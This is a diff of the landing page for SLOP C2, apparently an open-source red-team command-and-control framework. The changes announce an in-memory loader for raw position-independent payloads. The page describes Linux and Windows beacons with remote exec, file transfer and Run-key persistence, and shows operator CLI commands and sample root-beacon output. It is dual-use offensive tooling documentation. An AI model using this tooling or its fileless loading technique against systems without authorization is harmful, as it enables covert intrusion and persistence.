@@ -3,14 +3,15 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>SLOP C2 — multiplayer command &amp; control in Blood</title>
-<meta name="description" content="SLOP C2: multiplayer command &amp; control written in Blood. KCP/UDP transport, ChaCha20-Poly1305, Linux and Windows beacons, operator CLI, web UI, and native GPU console.">
+<title>SLOP C2 0.0.2 — PIC release — multiplayer command &amp; control in Blood</title>
+<meta name="description" content="SLOP C2 0.0.2: multiplayer command &amp; control written in Blood. Compile Blood source to raw position-independent code (PIC) for Linux and Windows x86_64, loaded in-memory by the beacon. KCP/UDP transport, ChaCha20-Poly1305, operator CLI, web UI, and native GPU console.">
 <meta name="theme-color" content="#0d0a0b">
 <meta property="og:type" content="website">
-<meta property="og:title" content="SLOP C2 — multiplayer command &amp; control in Blood">
-<meta property="og:description" content="KCP-over-UDP teamserver, ChaCha20-Poly1305, static Linux + Windows beacons, and a native Blood operator UI.">
-<meta property="og:image" content="media/poster.png">
+<meta property="og:title" content="SLOP C2 0.0.2 — BLOOD → PIC">
+<meta property="og:description" content="Blood source compiles to raw x86_64 PIC for Linux + Windows, loaded in-memory by the SLOP C2 beacon. KCP-over-UDP teamserver, ChaCha20-Poly1305, and a native Blood operator UI.">
+<meta property="og:image" content="media/pic-release.png">
 <meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:image" content="media/pic-release.png">
 <meta name="twitter:site" content="@syndrowm">
 <meta name="twitter:creator" content="@syndrowm">
 <link rel="icon" href="favicon.ico" sizes="any">
@@ -49,6 +50,10 @@ h2 { font-size:13px; letter-spacing:2px; text-transform:uppercase; color:var(--m
 pre { background:#120c0d; border:1px solid var(--border); border-radius:10px; padding:14px; overflow:auto; font:13px/1.5 var(--mono); color:#f0dde0; }
 pre .c { color:var(--muted); } pre .g { color:var(--ok); } pre .b { color:var(--accent); }
 .cols { display:grid; grid-template-columns:1fr 1fr; gap:14px; }
+.shot { width:100%; display:block; border-radius:8px; border:1px solid var(--border); }
+.feat { margin:10px 0 0; padding-left:18px; color:var(--muted); font-size:14px; }
+.feat li { margin:4px 0; }
+.feat b { color:var(--fg); }
 footer { color:var(--muted); font-size:13px; border-top:1px solid var(--border); padding:24px 0 40px; text-align:center; }
 @media (max-width:820px){ .grid,.arch,.cols{grid-template-columns:1fr;} h1{font-size:38px;} }
 </style>
@@ -57,8 +62,10 @@ footer { color:var(--muted); font-size:13px; border-top:1px solid var(--border);
 <div class="wrap">
   <header>
     <h1>SLOP <span>C2</span></h1>
-    <p class="tag">Multiplayer command &amp; control written in Blood. KCP over UDP, ChaCha20-Poly1305, Linux + Windows beacons, native GPU operator UI.</p>
+    <p class="tag">Multiplayer command &amp; control written in Blood. KCP over UDP, ChaCha20-Poly1305, Linux + Windows beacons, native GPU operator UI, and raw position-independent payloads.</p>
     <div class="badges">
+      <span class="pill"><b>0.0.2</b> PIC release</span>
+      <span class="pill"><b>BLOOD → PIC</b> raw x86_64</span>
       <span class="pill"><b>Linux + Windows</b> beacons</span>
       <span class="pill"><b>KCP/UDP</b> transport</span>
       <span class="pill"><b>ChaCha20-Poly1305</b> wire crypto</span>
@@ -73,21 +80,51 @@ footer { color:var(--muted); font-size:13px; border-top:1px solid var(--border);
   </div>
 
   <section>
+    <h2>New in 0.0.2 · Blood → PIC</h2>
+    <div class="cols">
+      <div class="card">
+        <h3>Blood source → raw position-independent code</h3>
+        <p>SLOP C2 0.0.2 compiles Blood source to a flat raw PIC blob for Linux x86_64 and Windows x86_64. The beacon loads the blob in-memory, flips it to executable, and calls the C ABI entry point directly.</p>
+        <ul class="feat">
+          <li><b>raw x86_64 PIC</b> — flat blob, entry at offset 0</li>
+          <li><b>C ABI</b> — <code>int32_t pic_entry(uint8_t *out_ptr, size_t out_len)</code></li>
+          <li><b>in-memory beacon loader</b> — RW allocate, RX protect, indirect call</li>
+          <li><b>Linux + Windows</b> — same blob contract on both beacon targets</li>
+        </ul>
+      </div>
+      <div class="card">
+        <img class="shot" src="media/pic-release.png" alt="SLOP C2 0.0.2 BLOOD to PIC release card with Linux and Windows hello-world PIC results">
+      </div>
+    </div>
+    <div style="margin-top:14px">
+<pre><span class="c"># compile Blood source to a raw x86_64 PIC blob (see pic/ + abi/)</span>
+python3 pic/emit.py --package pic/examples/hello --target linux --out payload-linux.bin
+python3 pic/emit.py --package pic/examples/hello --target windows --out payload-win.bin
+
+<span class="c"># then run it in-memory on a beacon from the operator CLI</span>
+<span class="b">alpha ❯</span> pic <beacon_id> payload-linux.bin
+  <span class="c">┌─ result #12 · status 0 · 21 B</span>
+  <span class="g">hello from Blood PIC</span></pre>
+    </div>
+  </section>
+
+  <section>
     <h2>What it does</h2>
     <div class="grid">
+      <div class="card"><h3>Blood → PIC payloads</h3><p>Compile Blood source to raw position-independent code for Linux and Windows x86_64. The beacon allocates executable memory, copies the blob in, and calls <code>pic_entry</code> — no file written to disk.</p></div>
       <div class="card"><h3>Multi-operator teamserver</h3><p>Authenticated operators share live beacon state, task queue, and event feed. Every task is attributed to the operator who ran it.</p></div>
       <div class="card"><h3>KCP/UDP beacon protocol</h3><p>Reliable ordered UDP with retransmit, fast resend, windowing, and fragmentation. Encrypted per-session envelopes with random nonces.</p></div>
       <div class="card"><h3>Cross-platform beacons</h3><p>474 KB static stripped musl ELF for Linux and 568 KB PE32+ for Windows. Same KCP/wire protocol; <code>cmd.exe</code>, <code>tasklist</code>, HKCU Run persistence on Windows.</p></div>
       <div class="card"><h3>Native Blood UI</h3><p>GPU-rendered operator console built with <code>pkg/ui</code>: beacon sidebar, session actions, framed output, live events.</p></div>
       <div class="card"><h3>Web UI + API</h3><p>Browser console served by the teamserver on <code>:8080</code> for remote operators over the tunnel.</p></div>
-      <div class="card"><h3>Styled operator CLI</h3><p>Colored tables, event icons, framed results, pretty prompt, plus machine-readable one-shot <code>--exec</code> mode.</p></div>
+      <div class="card"><h3>Styled operator CLI</h3><p>Colored tables, event icons, framed results, pretty prompt, plus machine-readable one-shot <code>--exec</code> mode, and <code>pic &lt;beacon_id&gt; &lt;local_blob_path&gt;</code> to run PIC payloads.</p></div>
     </div>
   </section>
 
   <section>
     <h2>Architecture</h2>
     <div class="arch">
-      <div class="box"><h3>Beacon (Linux + Windows)</h3><ul><li>KCP session over UDP/4000</li><li>ChaCha20-Poly1305 envelopes</li><li>exec / ls / cat / upload / download</li><li>sysinfo / ps / netstat / env</li><li>sleep + jitter / persist / exit</li><li>static ELF + PE32+ builds</li></ul></div>
+      <div class="box"><h3>Beacon (Linux + Windows)</h3><ul><li>KCP session over UDP/4000</li><li>ChaCha20-Poly1305 envelopes</li><li>exec / ls / cat / upload / download</li><li>sysinfo / ps / netstat / env</li><li>pic — in-memory raw x86_64 PIC loader</li><li>sleep + jitter / persist / exit</li><li>static ELF + PE32+ builds</li></ul></div>
       <div class="box"><h3>Teamserver</h3><ul><li>UDP 4000 — KCP beacons</li><li>TCP 4001 — operator line API</li><li>HTTP 8080 — web UI + JSON API</li><li>Task queue, events, operator auth</li><li>Beacon recovery after restart</li></ul></div>
       <div class="box"><h3>Operators</h3><ul><li>Native <code>bin/c2ui</code> (pkg/ui)</li><li>Browser UI at <code>:8080</code></li><li>CLI <code>bin/operator</code></li><li>Multiple concurrent sessions</li><li>Shared live event feed</li></ul></div>
     </div>
@@ -107,7 +144,10 @@ footer { color:var(--muted); font-size:13px; border-top:1px solid var(--border);
 
 <span class="c"># operator CLI</span>
 ./bin/operator --server 127.0.0.1:4001 \
-  --user alpha --pass alphapass</pre>
+  --user alpha --pass alphapass
+
+<span class="c"># run a raw PIC blob in-memory on a beacon</span>
+<span class="b">alpha ❯</span> pic &lt;beacon_id&gt; payload-linux.bin</pre>
       </div>
       <div>
 <pre><span class="c"># beacon (single static binary)</span>
@@ -135,7 +175,7 @@ cd native-ui &amp;&amp; BLOOD_CC=$HOME/.local/bin/wgpu-clang \
   <span class="g">● ONLINE</span>  gemini.oscorpi.com    root    Linux/x86_64   10.100.100.6:54752     5000ms  0
   <span class="g">● ONLINE</span>  triton                root    Linux/x86_64   10.100.100.12:34255    5000ms  0
 
-<span class="b">alpha ❯</span> sysinfo 6515953632351790436
+<span class="b">alpha ❯</span> sysinfo <beacon_id>
   <span class="c">┌─ result #11 · status 0 · 149 B</span>
 hostname: gemini.oscorpi.com
 user: root
@@ -144,7 +184,7 @@ arch: x86_64
 id: uid=0(root) gid=0(root) groups=0(root)</pre>
   </section>
 
-  <footer>SLOP C2 · built with Blood 0.0.29 · <a href="https://github.com/syndrowm/slopC2#readme">README</a> · <a href="https://x.com/syndrowm">@syndrowm</a> · for authorized red-team use only</footer>
+  <footer>SLOP C2 0.0.2 · built with Blood 0.0.29 · <a href="https://github.com/syndrowm/slopC2#readme">README</a> · <a href="https://x.com/syndrowm">@syndrowm</a> · for authorized red-team use only</footer>
 </div>
 </body>
 </html>
